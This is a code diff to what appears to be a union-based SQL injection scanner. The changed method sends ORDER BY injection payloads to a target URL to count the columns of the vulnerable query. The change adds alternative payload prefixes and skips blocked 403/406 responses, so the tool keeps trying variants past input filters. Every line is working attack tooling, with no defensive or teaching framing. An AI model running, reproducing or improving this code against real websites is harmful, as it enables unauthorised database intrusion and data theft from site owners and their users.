@@ -114,16 +114,18 @@ class UnionSQLiScanner:
         encode_b64: bool = False,
         quote_prefix: str = "",
     ) -> Optional[int]:
-        base_resp = self._send(url, f"{quote_prefix}+order+by+1--+", method, post_data, post_param, encode_b64)
-        if base_resp.error or PayloadRegistry.detect_sql_error(base_resp.text):
-            return None
+        for order_prefix in PayloadRegistry.ORDER_BY_PREFIXES:
+            base_resp = self._send(url, f"{quote_prefix}{order_prefix}1--+", method, post_data, post_param, encode_b64)
+            if base_resp.error or base_resp.status_code in (403, 406) or PayloadRegistry.detect_sql_error(base_resp.text):
+                continue
 
-        for col in range(self.m.config.order_start, self.m.config.max_columns + 1):
-            resp = self._send(url, f"{quote_prefix}+order+by+{col}--+", method, post_data, post_param, encode_b64)
-            if PayloadRegistry.detect_sql_error(resp.text) or (
-                difflib.SequenceMatcher(None, base_resp.text, resp.text).ratio() < 0.85
-            ):
-                return col - 1 if col > 1 else None
+            for col in range(self.m.config.order_start, self.m.config.max_columns + 1):
+                resp = self._send(url, f"{quote_prefix}{order_prefix}{col}--+", method, post_data, post_param, encode_b64)
+                if PayloadRegistry.detect_sql_error(resp.text) or (
+                    difflib.SequenceMatcher(None, base_resp.text, resp.text).ratio() < 0.85
+                ):
+                    return col - 1 if col > 1 else None
+            return None
         return None
 
     def find_injectable_columns(
